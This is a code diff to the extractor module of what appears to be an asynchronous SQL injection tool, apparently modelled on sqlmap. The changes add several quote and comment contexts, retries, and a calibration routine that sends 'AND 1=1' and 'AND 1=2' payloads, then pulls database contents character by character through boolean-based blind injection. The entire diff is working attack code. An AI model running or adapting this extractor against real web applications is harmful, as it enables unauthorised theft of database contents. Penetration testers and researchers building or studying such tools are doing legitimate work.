@@ -1,8 +1,14 @@
-import asyncio
+from typing import Optional
+from loguru import logger as log
 from sqmapx.core.dbms import DBMS
-from sqmapx.utils.logger import setup_logger
 
-log = setup_logger()
+QUOTE_CONTEXTS = [
+    ("'", "--"),
+    ("", "--"),
+    ('"', "--"),
+    ("')", "--"),
+]
+
 
 class Extractor:
     def __init__(self, requester, method, url, param, params, dbms_name,
@@ -17,17 +23,19 @@ class Extractor:
         self.false_len = false_marker
         self.threshold = 0
         self.base_value = ""
+        self.quote_char = "'"
+        self.comment = "--"
         self.baseline = 0
         self.max_len = max_len
 
-    async def _send(self, payload: str) -> int:
+    async def _send(self, payload: str) -> Optional[int]:
         p = dict(self.params)
         p[self.param] = payload
         if self.method == "GET":
             r = await self.req.request("GET", self.url, params=p)
         else:
             r = await self.req.request(self.method, self.url, data=p)
-        return r["length"] if r else 0
+        return r["length"] if r is not None else None
 
     def _is_true(self, length: int) -> bool:
         if self.true_len > self.false_len:
@@ -35,11 +43,15 @@ class Extractor:
         return length < self.threshold
 
     async def _check(self, sql: str) -> bool:
-        payload = f"{self.base_value}' AND {sql}--"
-        length = await self._send(payload)
-        return self._is_true(length)
+        payload = f"{self.base_value}{self.quote_char} AND {sql}{self.comment}"
+        for attempt in range(3):
+            length = await self._send(payload)
+            if length is not None:
+                return self._is_true(length)
+            log.debug(f"Extraction request failed (attempt {attempt + 1}/3): {payload[:60]}")
+        raise RuntimeError("Target became unreachable during boolean extraction")
 
-    async def _extract_char(self, expr: str, pos: int) -> str:
+    async def _extract_char(self, expr: str, pos: int) -> Optional[str]:
         sub = self.dbms.substr(expr, pos, 1)
         lo, hi = 32, 126
         while lo < hi:
@@ -71,29 +83,35 @@ class Extractor:
         return "".join(result)
 
     async def calibrate(self) -> bool:
-        for base in ["1", "2", "3", "0", ""]:
-            p = dict(self.params)
-            p[self.param] = base
-            b = await self.req.request("GET", self.url, params=p) if self.method == "GET" \
-                else await self.req.request(self.method, self.url, data=p)
-            if not b:
-                continue
-            self.baseline = b["length"]
+        for quote_char, comment in QUOTE_CONTEXTS:
+            for base in ["1", "2", "3", "0", ""]:
+                p = dict(self.params)
+                p[self.param] = base
+                b = (await self.req.request("GET", self.url, params=p) if self.method == "GET"
+                     else await self.req.request(self.method, self.url, data=p))
+                if not b:
+                    continue
+                self.baseline = b["length"]
 
-            p[self.param] = f"{base}' AND 1=1--"
-            t = await self.req.request("GET", self.url, params=p) if self.method == "GET" \
-                else await self.req.request(self.method, self.url, data=p)
+                p[self.param] = f"{base}{quote_char} AND 1=1{comment}"
+                t = (await self.req.request("GET", self.url, params=p) if self.method == "GET"
+                     else await self.req.request(self.method, self.url, data=p))
 
-            p[self.param] = f"{base}' AND 1=2--"
-            f = await self.req.request("GET", self.url, params=p) if self.method == "GET" \
-                else await self.req.request(self.method, self.url, data=p)
+                p[self.param] = f"{base}{quote_char} AND 1=2{comment}"
+                f = (await self.req.request("GET", self.url, params=p) if self.method == "GET"
+                     else await self.req.request(self.method, self.url, data=p))
 
-            if t and f and t["length"] != f["length"]:
-                self.true_len = t["length"]
-                self.false_len = f["length"]
-                self.threshold = (t["length"] + f["length"]) // 2
-                self.base_value = base
-                log.success(f"Calibrated with base='{base}': true={t['length']} false={f['length']}")
-                return True
-        log.warning("Calibration failed after trying all base values")
+                if t and f and t["length"] != f["length"]:
+                    self.true_len = t["length"]
+                    self.false_len = f["length"]
+                    self.threshold = (t["length"] + f["length"]) // 2
+                    self.base_value = base
+                    self.quote_char = quote_char
+                    self.comment = comment
+                    log.success(
+                        f"Calibrated with base='{base}' quote='{quote_char}': "
+                        f"true={t['length']} false={f['length']}"
+                    )
+                    return True
+        log.warning("Calibration failed after trying all base values and quote contexts")
         return False
